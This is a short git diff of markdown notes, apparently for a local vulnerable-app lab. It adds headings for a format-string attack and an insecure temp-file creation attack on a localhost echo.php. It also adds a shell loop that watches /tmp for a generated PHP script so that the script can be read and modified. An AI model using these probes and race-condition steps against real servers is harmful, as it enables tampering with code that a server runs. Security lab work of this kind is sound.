@@ -27,17 +27,19 @@ command injection payload
 
 ```
 
-Format String Attack 
+### Format String Attack 
 
 ```
 curl "http://127.0.0.1:8081/echo.php?input=%p%p%p"
 ```
 
-Insecure Temp File Creation 
+### Insecure Temp File Creation 
 
 ```
 curl -i http://127.0.0.1:8081/echo.php`
 ```
 
+check /tmp folder to when php file is created, this can be modified
 ```
 while true; do php_file=$(ls /tmp/php_script_*.php 2>/dev/null); if [ -n "$php_file" ]; then cat "$php_file"; break; fi; sleep 1; done
+```
